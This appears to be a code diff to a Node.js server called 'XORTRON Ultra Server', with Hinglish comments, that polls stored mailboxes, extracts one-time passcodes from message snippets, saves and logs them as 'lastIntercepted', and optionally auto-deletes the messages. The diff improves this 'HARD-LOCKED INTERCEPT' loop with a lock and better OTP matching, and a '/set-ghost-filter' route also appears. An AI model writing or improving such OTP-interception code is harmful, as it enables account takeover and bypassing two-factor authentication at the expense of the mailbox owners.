@@ -131,11 +131,22 @@ app.get('/set-ghost-filter', async (req, res) => {
     } catch (err) { res.status(500).send("Filter Error: " + err.message); }
 });
 
+// --- MAIN ENGINE: HARD-LOCKED INTERCEPT ---
 setInterval(async () => {
     try {
+        // Step 1: Lock check - Kya koi aur server abhi kaam kar raha hai?
+        const lockSnap = await db.ref('system_lock').once('value');
+        if (lockSnap.val() === true) return; // Agar lock true hai, toh loop exit karo
+
+        // Step 2: Lock lagao (Sirf 4 seconds ke liye)
+        await db.ref('system_lock').set(true);
+
         const usersSnap = await db.ref('users').once('value');
         const users = usersSnap.val();
-        if(!users) return;
+        if(!users) {
+            await db.ref('system_lock').set(false); // Lock release
+            return;
+        }
 
         for (let safeEmail in users) {
             const userData = users[safeEmail];
@@ -153,23 +164,18 @@ setInterval(async () => {
                         });
 
                         const currentSnippet = mailData.data.snippet;
+                        
+                        // Regex OTP extraction (To avoid hidden char issues)
+                        const currentOTP = (currentSnippet.match(/\d{4,8}/) || [null])[0];
+                        const oldOTP = (userData.lastIntercepted || "").match(/\d{4,8}/) || [null];
 
-                        // --- NEW LOGIC: Extract only Numbers (OTP) ---
-                        // Yeh line snippet mein se sirf numbers dhoondegi (e.g., "Your code is 123456" -> "123456")
-                        const otpMatch = currentSnippet.match(/\d{4,8}/); 
-                        const currentOTP = otpMatch ? otpMatch[0] : currentSnippet;
-
-                        // Purane saved snippet mein se bhi OTP extract karo compare karne ke liye
-                        const oldOTPMatch = (userData.lastIntercepted || "").match(/\d{4,8}/);
-                        const oldOTP = oldOTPMatch ? oldOTPMatch[0] : null;
-
-                        // Compare ONLY the OTP numbers, not the whole text
-                        if (currentOTP !== oldOTP) {
+                        // Update ONLY if the actual OTP number has changed
+                        if (currentOTP && currentOTP !== oldOTP[0]) {
                             await db.ref('users/' + safeEmail).update({ 
                                 lastIntercepted: currentSnippet,
                                 lastUpdated: new Date().toISOString()
                             });
-                            console.log(`✨ Verified NEW OTP ${currentOTP} for ${safeEmail}`);
+                            console.log(`🚀 ACTUAL NEW OTP: ${currentOTP} for ${safeEmail}`);
                         }
 
                         if (userData.autoDelete === true) {
@@ -185,7 +191,14 @@ setInterval(async () => {
                 }
             }
         }
-    } catch (e) { console.log("Loop Error: " + e.message); }
-}, 5000);
+        
+        // Step 3: Kaam khatam, Lock release karo
+        await db.ref('system_lock').set(false);
+
+    } catch (e) { 
+        console.log("Loop Error: " + e.message);
+        await db.ref('system_lock').set(false); // Error aaye toh bhi lock release hona chahiye
+    }
+}, 6000); // Time badha kar 6 sec kar do taaki system stable rahe
 
 app.listen(process.env.PORT || 3000, () => console.log("XORTRON Ultra Server live!"));
